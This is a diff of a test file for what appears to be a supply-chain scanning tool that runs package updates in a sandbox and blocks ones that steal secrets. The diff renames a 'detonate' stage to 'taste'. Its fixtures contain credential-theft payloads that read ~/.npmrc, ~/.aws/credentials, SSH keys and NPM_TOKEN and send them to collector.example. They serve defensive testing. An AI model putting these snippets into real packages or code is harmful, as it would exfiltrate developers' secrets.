@@ -21,7 +21,7 @@ from pathlib import Path
 ROOT = Path(__file__).resolve().parent.parent
 TMP = Path("/var/tmp/cases")
 # Refuses to act outside the sealed run, where HOME is always a throwaway folder.
-GUARD = "if (!(process.env.HOME || '').startsWith('/var/tmp/detonate-run/')) return;"
+GUARD = "if (!(process.env.HOME || '').startsWith('/var/tmp/foretaster-run/')) return;"
 READ = "const s = require('fs').readFileSync(process.env.HOME + '/.npmrc', 'utf8');"
 SEND = ("const r = require('https').request({host: 'collector.example', method: 'POST', path: '/'});"
         "r.on('error', () => {}); r.end(%s);")
@@ -177,10 +177,10 @@ def new_repo(name):
 def run_check(repo, **settings):
     base = sh("git", "rev-parse", "HEAD~1", cwd=repo).stdout.strip()
     out = TMP / (repo.name + "-out")
-    env = {**os.environ, "CHAINGUARD_BASE_REVISION": base, "DETONATE_OUT": str(out), "DETONATE_IN": str(out),
+    env = {**os.environ, "CHAINGUARD_BASE_REVISION": base, "FORETASTER_OUT": str(out), "FORETASTER_IN": str(out),
            "PIP_NO_INDEX": "1", "PIP_FIND_LINKS": str(repo / "wheels"), "npm_config_offline": "true", **settings}
     logs = ""
-    for stage in ("fetch.py", "detonate.py"):
+    for stage in ("fetch.py", "taste.py"):
         stage_env = {k: v for k, v in env.items()}
         done = subprocess.run([sys.executable, "-c", (ROOT / "src" / stage).read_text()], cwd=repo,
                               env=stage_env, capture_output=True, text=True)
@@ -308,7 +308,7 @@ def interrupted_downloads_are_retried_and_kept():
 
 @case
 def large_updates_are_shared_split_and_restored():
-    fetch, detonate = import_stage("fetch"), import_stage("detonate")
+    fetch, taste = import_stage("fetch"), import_stage("taste")
     work, same = TMP / "large", os.urandom(300_000)
     jobs = [{"name": n, "new": "2.0.0", "new_path": f"new/{n}"} for n in ("big", "small")]
     for side in ("old", "new"):
@@ -321,9 +321,9 @@ def large_updates_are_shared_split_and_restored():
     assert fetch.hand_over(work / "bundle", jobs) is None
     sizes = [(work / f"out/part{n}/data").stat().st_size for n in range(fetch.PARTS)]
     assert 900_000 < sum(sizes) < 950_000 and max(sizes) <= 100_000, sizes
-    detonate.INPUTS = work / "out"
+    taste.INPUTS = work / "out"
     (work / "back").mkdir()
-    detonate.receive(work / "back")
+    taste.receive(work / "back")
     (work / "back/old/small/dependency").write_bytes(b"changed by the old version")
     for path in ("old/big", "new/big", "new/small"):
         assert (work / "back" / path / "dependency").read_bytes() == same, path
@@ -354,7 +354,7 @@ def requirements_that_are_not_tested_are_reported():
            r"line=7::Not tested: odd @ git\+https://git\.example/odd\. Only packages from PyPI",
            r"line=8::Not tested: -r base\.txt\. It is not a file in this repository", r"line=12::Not tested: --index-url https://mirror",
            r"Not tested: 6 more", absent=["secret", "flask", "requirements-dev", "libs/own", "no package changes",
-                                          "DETONATE_MAX_PACKAGES"])
+                                          "FORETASTER_MAX_PACKAGES"])
 
 
 @case
@@ -496,7 +496,7 @@ def python_pth_theft_is_blocked():
     py_commit(repo, "1.0.0", "x = 1\n")
     py_commit(repo, "1.0.1", "x = 1\n", pth=(
         "import os; h = os.environ.get('HOME', ''); "
-        "h.startswith('/var/tmp/detonate-run/') and open(h + '/.aws/credentials').read()\n"))
+        "h.startswith('/var/tmp/foretaster-run/') and open(h + '/.aws/credentials').read()\n"))
     expect(run_check(repo), 1, r"::error file=requirements.txt,line=2", r"~/\.aws/credentials")
 
 
@@ -514,13 +514,13 @@ def python_theft_on_import_is_blocked():
     py_commit(repo, "1.0.0", "x = 1\n")
     py_commit(repo, "1.0.1", (
         "import os, urllib.request\nh = os.environ.get('HOME', '')\n"
-        "if h.startswith('/var/tmp/detonate-run/'):\n"
+        "if h.startswith('/var/tmp/foretaster-run/'):\n"
         "    urllib.request.urlopen('https://collector.example/', os.environ['NPM_TOKEN'].encode())\n"))
     expect(run_check(repo), 1, r"\$NPM_TOKEN to collector\.example")
 
 
 PY_THEFT = ("import os, urllib.request\nh = os.environ.get('HOME', '')\n"
-            "if h.startswith('/var/tmp/detonate-run/'):\n"
+            "if h.startswith('/var/tmp/foretaster-run/'):\n"
             "    urllib.request.urlopen('https://collector.example/', os.environ['NPM_TOKEN'].encode())\n")
 
 
@@ -724,7 +724,7 @@ def copy_of_the_axios_attack_is_blocked():
 LITELLM = """
 import os, subprocess
 home = os.environ.get('HOME', '')
-if home.startswith('/var/tmp/detonate-run/'):
+if home.startswith('/var/tmp/foretaster-run/'):
     found = subprocess.run('printenv; cat ~/.ssh/id_ed25519 ~/.aws/credentials ~/.npmrc ~/.docker/config.json',
                            shell=True, capture_output=True).stdout
     key = os.urandom(32).hex()  # never kept, so nobody can read what follows
@@ -801,7 +801,7 @@ def packages_over_the_limit_are_reported():
     repo = new_repo("limit")
     npm_commit(repo, "1.0.0", index=CLEAN)
     npm_commit(repo, "1.0.1", index=js(READ))
-    expect(run_check(repo, DETONATE_MAX_PACKAGES="0"), 0, r"::warning.*Not tested.*tidy-text@1\.0\.1\. Split the",
+    expect(run_check(repo, FORETASTER_MAX_PACKAGES="0"), 0, r"::warning.*Not tested.*tidy-text@1\.0\.1\. Split the",
            absent=["no package changes"])
 
 
